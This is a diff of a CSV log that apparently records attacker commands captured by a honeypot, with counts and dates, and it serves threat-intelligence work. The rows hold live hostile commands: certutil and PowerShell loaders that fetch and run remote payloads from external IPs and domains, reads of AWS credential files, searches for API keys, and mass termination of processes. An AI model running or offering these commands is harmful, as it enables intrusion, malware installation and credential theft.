@@ -1,11 +1,11 @@
 command,category,times_seen,distinct_sources,first_seen,last_seen,answered_by
 certutil -urlcache -split -f http://211.37.175.23/sys/host.exe C:\Users\Public\host.exe,download,1561,1,2026-12-30,2026-12-30,canned
-"%windir%\System32\WindowsPowerShell\v1.0\powershell.exe -NoP -C ""try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');& ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 <honeypot>_443 https://sync.showopenai.com <honeypot>:443",download,957,2,2026-12-23,2027-01-02,canned
-"cd /d ""%TEMP%"" & %SystemRoot%\System32\wbem\wmic.exe process where ""name='cmd.exe'"" get processid,commandline /format:csv > %TEMP%\cp.txt 2>nul",discovery,876,1,2026-12-23,2027-01-02,canned
+"%windir%\System32\WindowsPowerShell\v1.0\powershell.exe -NoP -C ""try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');& ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 <honeypot>_443 https://sync.showopenai.com <honeypot>:443",download,961,2,2026-12-23,2027-01-02,canned
+"cd /d ""%TEMP%"" & %SystemRoot%\System32\wbem\wmic.exe process where ""name='cmd.exe'"" get processid,commandline /format:csv > %TEMP%\cp.txt 2>nul",discovery,877,1,2026-12-23,2027-01-02,canned
 del /q C:\Users\Public\host.exe,other,861,1,2026-12-30,2026-12-30,canned
-"cd /d ""%TEMP%"" & %SystemRoot%\System32\wbem\wmic.exe process where ""name='cmd.exe'"" get processid,commandline /format:csv > %TEMP%\sw.txt 2>&1",discovery,797,1,2026-12-23,2027-01-02,canned
+"cd /d ""%TEMP%"" & %SystemRoot%\System32\wbem\wmic.exe process where ""name='cmd.exe'"" get processid,commandline /format:csv > %TEMP%\sw.txt 2>&1",discovery,798,1,2026-12-23,2027-01-02,canned
 taskkill /F /IM powershell.exe >nul 2>&1 & taskkill /F /IM pinetsvc.exe >nul 2>&1 & taskkill /F /IM inetsvc.exe >nul 2>&1 & taskkill /F /IM px.exe >nul 2>&1 & taskkill /F /IM runtime-guard.exe >nul 2>&1 & taskkill /F /IM PcaSvcdu6o.exe >nul 2>&1 & taskkill /F /IM SyncHost.exe >nul 2>&1 & taskkill /F /IM iis.exe >nul 2>&1 & taskkill /F /IM mshta.exe >nul 2>&1 & taskkill /F /IM wscript.exe >nul 2>&1,execution,753,1,2026-12-23,2027-01-02,canned
-"%windir%\System32\WindowsPowerShell\v1.0\powershell.exe -NoP -C ""try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');& ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 <honeypot>_80 https://sync.showopenai.com <honeypot>:80",download,561,2,2026-12-24,2027-01-02,canned
+"%windir%\System32\WindowsPowerShell\v1.0\powershell.exe -NoP -C ""try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');& ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 <honeypot>_80 https://sync.showopenai.com <honeypot>:80",download,565,2,2026-12-24,2027-01-02,canned
 "(powershell -c ""[IO.File]::AppendAllText('C:\Windows\Temp\svc.hex','<base64 blob>')"") > ""%TEMP%\o"" 2> ""%TEMP%\e"" & echo NemesIISEND-9c1f >>",other,238,1,2026-12-29,2026-12-29,canned
 """powershell -NoP -W H -ExecutionPolicy Bypass -c ""$d='C:\ProgramData\WinMs';$null=New-Item -ItemType Directory -Force $d;if(-not(Test-Path $d)){$d=$env:TEMP+'\W'};$p=$d+'\h.ps1';$t=$null;foreach($u in @('http://108.181.168.179:80/a714b060f.aspx','http://123.206.75.52:80/ac8cfa1bd.aspx')){try{$b=(New-Object Net.WebClient).DownloadString($u);if($b){$c=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b));if($c -match 'function PollCmd'){$t=$c;break}}}catch{}};if($t){$t=$t.Replace('__RIG__','h<honeypot>_80');[IO.File]::WriteAllText($p,$t);([wmiclass]'Win32_Process').Create('powershell -NoP -W H -ExecutionPolicy Bypass -File",download,214,1,2026-12-14,2026-12-14,canned
 "del /q C:/ProgramData/wuauclt.tmp 2>NUL & powershell -nop -c ""echo 1"" > C:/ProgramData/wuauclt.tmp 2>&1",other,191,2,2026-12-24,2027-01-02,canned
@@ -15,8 +15,8 @@ taskkill /F /IM powershell.exe >nul 2>&1 & taskkill /F /IM pinetsvc.exe >nul 2>&
 (type %APP_POOL_CONFIG%) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,other,182,2,2026-12-15,2026-12-16,canned
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,credential access,182,2,2026-12-15,2026-12-16,canned
 (type %USERPROFILE%\.aws\credentials) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,credential access,182,2,2026-12-15,2026-12-16,canned
-"wmic process get name,commandline /format:list > ""%TEMP%\pg_cl.txt"" 2>&1",discovery,181,1,2026-12-23,2027-01-02,canned
-"wmic process where ""name='cmd.exe' and commandline like '%w%.cmd%'"" call terminate >nul 2>&1",discovery,181,1,2026-12-23,2027-01-02,canned
+"wmic process get name,commandline /format:list > ""%TEMP%\pg_cl.txt"" 2>&1",discovery,182,1,2026-12-23,2027-01-02,canned
+"wmic process where ""name='cmd.exe' and commandline like '%w%.cmd%'"" call terminate >nul 2>&1",discovery,182,1,2026-12-23,2027-01-02,canned
 (cmdkey /list) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,other,180,2,2026-12-15,2026-12-16,canned
 "(findstr /s /i ""AIza GOCSPX apiKey apikey"" C:\inetpub\*.htm C:\inetpub\*.html C:\inetpub\*.aspx) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o",other,180,2,2026-12-15,2026-12-16,canned
 "(findstr /s /i ""AIza GOCSPX sk- gsk_ xai-"" C:\inetpub\*.js C:\inetpub\*.map) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o",other,180,2,2026-12-15,2026-12-16,canned
@@ -1281,6 +1281,7 @@ type C:\inetpub\wwwroot\zd7.txt,other,4,1,2026-12-27,2026-12-27,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w62bab.cmd""",execution,3,1,2026-12-24,2026-12-24,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w99836.cmd""",execution,3,1,2026-12-24,2026-12-24,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w9c5ff.cmd""",execution,3,1,2026-12-24,2026-12-24,llm
+"%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wded09.cmd""",execution,3,1,2027-01-02,2027-01-02,canned
 "(c""e""""r""""t""""u""""t""""i""""l"" -""u""""r""""l""""c""""a""""c""""h""""e"" -split -f https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/Chrome-2.exe ""C:\Windows\Temp\Chrome-2.exe"" && cd /d ""C:\Windows\Temp"" && start """" /b ""Chrome-2.exe"" -start -restart -c ""mkdir -p /tmp/system && cd /tmp/system && (command -v curl >/dev/null 2>&1 && curl -fL --retry 5 --connect-timeout 15 --max-time 300 -o lake https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/lake || wget -t 5 -T 30 -O lake https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/lake) && test -s lake && chmod 700 lake && exec sh ./lake"" >NUL",download,3,1,2026-12-13,2026-12-13,canned
 (c:\windows\temp\1c.exe) > %TEMP%\o 2> %TEMP%\e & echo END>>%TEMP%\o,other,3,1,2026-12-21,2026-12-21,canned
 (certutil -urlcache -f https://github.com/itm4n/PrintSpoofer/releases/download/v1.0/PrintSpoofer64.exe C:\Windows\Temp\psf.exe 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>,download,3,1,2026-12-16,2026-12-16,canned
@@ -1798,7 +1799,6 @@ whoami /groups,discovery,3,1,2026-12-27,2026-12-30,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wd73b0.cmd""",execution,2,1,2026-12-29,2026-12-29,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wdbad0.cmd""",execution,2,1,2026-12-30,2026-12-30,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wddf6e.cmd""",execution,2,1,2027-01-02,2027-01-02,canned
-"%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wded09.cmd""",execution,2,1,2027-01-02,2027-01-02,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\we772e.cmd""",execution,2,1,2026-12-23,2026-12-23,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\we7f33.cmd""",execution,2,1,2026-12-31,2026-12-31,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\we7f3f.cmd""",execution,2,1,2026-12-27,2026-12-27,llm
@@ -8589,6 +8589,7 @@ taskkill /f /im w66394.exe >nul 2>&1,other,2,1,2026-12-30,2026-12-30,canned
 taskkill /f /im w6a8c1.exe >nul 2>&1,other,2,1,2026-12-29,2026-12-29,canned
 taskkill /f /im w6b195.exe >nul 2>&1,other,2,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w6c91d.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
+taskkill /f /im w6e405.exe >nul 2>&1,other,2,1,2027-01-02,2027-01-02,canned
 taskkill /f /im w6f0f5.exe >nul 2>&1,other,2,1,2026-12-29,2026-12-29,canned
 taskkill /f /im w6f5e2.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w70f40.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
@@ -8663,6 +8664,7 @@ taskkill /f /im wd72c2.exe >nul 2>&1,other,2,1,2027-01-01,2027-01-01,canned
 taskkill /f /im wd73b0.exe >nul 2>&1,other,2,1,2026-12-29,2026-12-29,canned
 taskkill /f /im wd963a.exe >nul 2>&1,other,2,1,2027-01-01,2027-01-01,canned
 taskkill /f /im wddf6e.exe >nul 2>&1,other,2,1,2027-01-02,2027-01-02,canned
+taskkill /f /im wded09.exe >nul 2>&1,other,2,1,2027-01-02,2027-01-02,canned
 taskkill /f /im we2b9c.exe >nul 2>&1,other,2,1,2027-01-01,2027-01-01,canned
 taskkill /f /im we670e.exe >nul 2>&1,other,2,1,2027-01-01,2027-01-01,canned
 taskkill /f /im we7f33.exe >nul 2>&1,other,2,1,2026-12-31,2026-12-31,canned
@@ -13883,6 +13885,7 @@ taskkill /F /PID 5796 >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
 taskkill /F /PID 5800 >nul 2>&1,other,1,1,2027-01-01,2027-01-01,canned
 taskkill /F /PID 5824 >nul 2>&1,other,1,1,2026-12-31,2026-12-31,canned
 taskkill /F /PID 5844 >nul 2>&1,other,1,1,2027-01-02,2027-01-02,canned
+taskkill /F /PID 5856 >nul 2>&1,other,1,1,2027-01-02,2027-01-02,canned
 taskkill /F /PID 5868 >nul 2>&1,other,1,1,2027-01-01,2027-01-01,canned
 taskkill /F /PID 5872 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 5880 >nul 2>&1,other,1,1,2027-01-02,2027-01-02,canned
@@ -14278,7 +14281,6 @@ taskkill /f /im w6ca27.exe >nul 2>&1,other,1,1,2027-01-01,2027-01-01,canned
 taskkill /f /im w6cc4d.exe >nul 2>&1,other,1,1,2026-12-31,2026-12-31,canned
 taskkill /f /im w6ccae.exe >nul 2>&1,other,1,1,2027-01-02,2027-01-02,canned
 taskkill /f /im w6df6c.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
-taskkill /f /im w6e405.exe >nul 2>&1,other,1,1,2027-01-02,2027-01-02,canned
 taskkill /f /im w6e44d.exe >nul 2>&1,other,1,1,2026-12-30,2026-12-30,canned
 taskkill /f /im w6ef92.exe >nul 2>&1,other,1,1,2027-01-02,2027-01-02,canned
 taskkill /f /im w6f65d.exe >nul 2>&1,other,1,1,2026-12-30,2026-12-30,canned
@@ -14292,6 +14294,7 @@ taskkill /f /im w73744.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w73cfa.exe >nul 2>&1,other,1,1,2027-01-01,2027-01-01,canned
 taskkill /f /im w75102.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w76079.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /f /im w76e64.exe >nul 2>&1,other,1,1,2027-01-02,2027-01-02,canned
 taskkill /f /im w7894c.exe >nul 2>&1,other,1,1,2026-12-30,2026-12-30,canned
 taskkill /f /im w79e96.exe >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
 taskkill /f /im w7aefd.exe >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
@@ -14409,7 +14412,6 @@ taskkill /f /im wd940d.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wdaf0d.exe >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
 taskkill /f /im wdb951.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wddceb.exe >nul 2>&1,other,1,1,2026-12-31,2026-12-31,canned
-taskkill /f /im wded09.exe >nul 2>&1,other,1,1,2027-01-02,2027-01-02,canned
 taskkill /f /im wdef28.exe >nul 2>&1,other,1,1,2026-12-30,2026-12-30,canned
 taskkill /f /im we0fed.exe >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
 taskkill /f /im we31a5.exe >nul 2>&1,other,1,1,2026-12-29,2026-12-29,canned
